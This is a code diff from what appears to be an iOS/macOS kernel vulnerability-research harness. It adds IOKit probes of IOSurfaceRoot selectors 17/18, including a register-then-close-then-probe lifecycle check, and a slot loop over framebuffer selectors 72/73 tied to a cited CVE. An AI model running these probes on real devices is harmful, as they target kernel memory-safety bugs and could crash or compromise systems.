@@ -359,6 +359,8 @@
                         KPWakeRxMsg rxMsg;
                         int rxCount = 0;
                         mach_msg_id_t firstMsgId = 0;
+                        mach_msg_size_t firstMsgSz = 0;
+                        uint64_t rxQ[6] = {0};
                         kern_return_t firstRxKr = KERN_OPERATION_TIMED_OUT;
                         for (int ri = 0; ri < 4; ri++) {
                             memset(&rxMsg, 0, sizeof(rxMsg));
@@ -366,7 +368,11 @@
                                                          0, sizeof(rxMsg), wakePort, 30, MACH_PORT_NULL);
                             if (ri == 0) firstRxKr = rkr;
                             if (rkr == KERN_SUCCESS) {
-                                if (rxCount == 0) firstMsgId = rxMsg.hdr.msgh_id;
+                                if (rxCount == 0) {
+                                    firstMsgId = rxMsg.hdr.msgh_id;
+                                    firstMsgSz = rxMsg.hdr.msgh_size;
+                                    memcpy(rxQ, rxMsg.body, sizeof(rxQ));
+                                }
                                 rxCount++;
                             } else {
                                 break;
@@ -376,15 +382,23 @@
                         kern_return_t remKr = io->callMethod(srConn, 18, NULL, 0, nIn, sizeof(nIn), NULL, NULL, NULL, NULL);
                         kern_return_t rem2Kr = io->callMethod(srConn, 18, NULL, 0, nIn, sizeof(nIn), NULL, NULL, NULL, NULL);
 
-                        // Safe post-close lifecycle check on isolated srConnB (bind realSid -> register -> close -> probe)
+                        // Safe post-close lifecycle check on isolated srConnB with fresh probeSurfB (bind -> register -> close -> probe)
                         kp_io_connect_t srConnB = 0;
                         kern_return_t bLuKr = KERN_FAILURE, bAddKr = KERN_FAILURE, bCloseKr = KERN_FAILURE, cAddKr = KERN_FAILURE;
+                        IOSurfaceRef probeSurfB = IOSurfaceCreate((__bridge CFDictionaryRef)@{
+                            (id)kIOSurfaceWidth: @64,
+                            (id)kIOSurfaceHeight: @64,
+                            (id)kIOSurfaceBytesPerElement: @4,
+                            (id)kIOSurfacePixelFormat: @((uint32_t)'BGRA')
+                        });
+                        uint32_t bSid = probeSurfB ? IOSurfaceGetID(probeSurfB) : realSid;
                         if (io->serviceOpen(srSvc, mach_task_self(), 0, &srConnB) == KERN_SUCCESS && srConnB) {
                             if (luOut) {
+                                uint64_t bLuIn = (uint64_t)bSid;
                                 luOutSz = 0xc68;
-                                bLuKr = io->callMethod(srConnB, 4, &luIn, 1, NULL, 0, NULL, NULL, luOut, &luOutSz);
+                                bLuKr = io->callMethod(srConnB, 4, &bLuIn, 1, NULL, 0, NULL, NULL, luOut, &luOutSz);
                             }
-                            uint64_t bIn[3] = { 0x2233445566778899ULL, (uint64_t)realSid, 0x1ULL };
+                            uint64_t bIn[3] = { 0x2233445566778899ULL, (uint64_t)bSid, 0x1ULL };
                             bAddKr = io->callAsyncStructMethod ?
                                 io->callAsyncStructMethod(srConnB, 17, wakePort, nRef, 2, bIn, sizeof(bIn), NULL, NULL) :
                                 io->callAsyncMethod(srConnB, 17, wakePort, nRef, 2, NULL, 0, bIn, sizeof(bIn), NULL, NULL, NULL, NULL);
@@ -393,9 +407,11 @@
                                 io->callAsyncStructMethod(srConnB, 17, wakePort, nRef, 2, bIn, sizeof(bIn), NULL, NULL) :
                                 io->callAsyncMethod(srConnB, 17, wakePort, nRef, 2, NULL, 0, bIn, sizeof(bIn), NULL, NULL, NULL, NULL);
                         }
+                        if (probeSurfB) CFRelease(probeSurfB);
 
-                        [report appendFormat:@"  IOSurfaceRoot notify(sel17/18): lu4=0x%x nullWake=0x%x add=0x%x dup=0x%x rx=(cnt=%d,first=0x%x,id=0x%x) rem=0x%x rem2=0x%x closeB=(lu=0x%x,add=0x%x,cls=0x%x,post=0x%x)\n",
-                         luKr, nullWakeKr, addKr, dupKr, rxCount, firstRxKr, (unsigned)firstMsgId, remKr, rem2Kr, bLuKr, bAddKr, bCloseKr, cAddKr];
+                        [report appendFormat:@"  IOSurfaceRoot notify(sel17/18): lu4=0x%x nullWake=0x%x add=0x%x dup=0x%x rx=(cnt=%d,first=0x%x,id=0x%x,sz=%u,q=[0x%llx,0x%llx,0x%llx,0x%llx]) rem=0x%x rem2=0x%x closeB=(lu=0x%x,add=0x%x,cls=0x%x,post=0x%x)\n",
+                         luKr, nullWakeKr, addKr, dupKr, rxCount, firstRxKr, (unsigned)firstMsgId, (unsigned)firstMsgSz,
+                         rxQ[0], rxQ[1], rxQ[2], rxQ[3], remKr, rem2Kr, bLuKr, bAddKr, bCloseKr, cAddKr];
                         mach_port_mod_refs(mach_task_self(), wakePort, MACH_PORT_RIGHT_SEND, -1);
                         mach_port_mod_refs(mach_task_self(), wakePort, MACH_PORT_RIGHT_RECEIVE, -1);
                     } else if (wakePort != MACH_PORT_NULL) {
@@ -569,6 +585,19 @@
                  s79Hits.count ? [s79Hits componentsJoinedByString:@","] : @"none",
                  s85Hits.count ? [s85Hits componentsJoinedByString:@","] : @"none",
                  s99Kr, out99, (unsigned long)s99Diff, s99W0, s27Kr, out27Sz, s54Kr];
+
+                // Probe sel=72 (register/unregister slot 0..11 in [uc+0x110], CVE-2026-112459 stop() loop) & sel=73
+                NSMutableArray<NSString *> *s72Res = [NSMutableArray array];
+                for (uint64_t slot = 0; slot <= 11; slot++) {
+                    uint64_t reg[4] = { 0x4b50353433000001ULL, 0x11223344ULL, slot, 0 };
+                    uint64_t unreg[4] = { 0, 0, slot, 0 };
+                    kern_return_t rReg = io->callMethod(fbC, 72, reg, 4, NULL, 0, NULL, NULL, NULL, NULL);
+                    uint64_t sc73[2] = { slot, 0 };
+                    kern_return_t r73 = io->callMethod(fbC, 73, sc73, 2, NULL, 0, NULL, NULL, NULL, NULL);
+                    kern_return_t rUnreg = io->callMethod(fbC, 72, unreg, 4, NULL, 0, NULL, NULL, NULL, NULL);
+                    [s72Res addObject:[NSString stringWithFormat:@"%llu=(0x%x,73=0x%x,u=0x%x)", slot, rReg, r73, rUnreg]];
+                }
+                [report appendFormat:@"  IOFB t=0 sel72/73(slots 0..11): [%@]\n", [s72Res componentsJoinedByString:@", "]];
                 io->serviceClose(fbC);
             }
         }
